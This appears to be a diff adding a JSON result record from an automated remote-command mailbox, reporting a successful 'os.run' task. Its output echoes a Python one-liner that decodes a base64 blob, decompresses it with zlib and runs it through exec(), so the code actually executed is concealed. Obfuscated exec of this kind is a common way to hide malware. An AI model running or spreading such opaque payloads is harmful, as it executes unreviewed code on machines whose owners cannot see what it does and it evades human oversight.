@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-sync-v3-visual-001",
+  "replyTo": "task-20261202-ig-dgx-sync-v3-visual-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T11:09:46.248612+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNpFUMFOxCAQvfMVeKJVuqXV6gaDiTGuxsTdizezMSyFhqQFMrSr/r2wxnh5zAzz5r08OwUPM47LIYBXOkYqAeQ3Ajlr0TAE4v9rBYsr3okxU9ADoaQ6JtAAHnJjEzzw+sW6JVavureylqCdrOxQ9cNXFb+dqo6XlbFOjqspXJ0umIQmxCRFFfiQ3jXjbcs44013zWhUctSivWG866jxMMlZDMlgJmcuyM+j7bVPZbBB84bsqZJhXkB/+GUOyyzeYNHlKs596pETo3YFlHVdpKPnXVfeBtBHsZFj1CgJYIutwyDdoAtXcoSNgHd73lytO8YLe9GUv/X+VqVopqLBmXTIJIOtwYe7lrESYe+EumtahvLQuzORZXgA6+aCPDzfb58eCQW/uL6wdU6btiUluy353cc6+cFkt9nkgECqv2VVn+TpZZlETta9Qz/6bIvk')).decode())\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-143946.log",
+    "duration_ms": 5821,
+    "success": true
+  }
+}
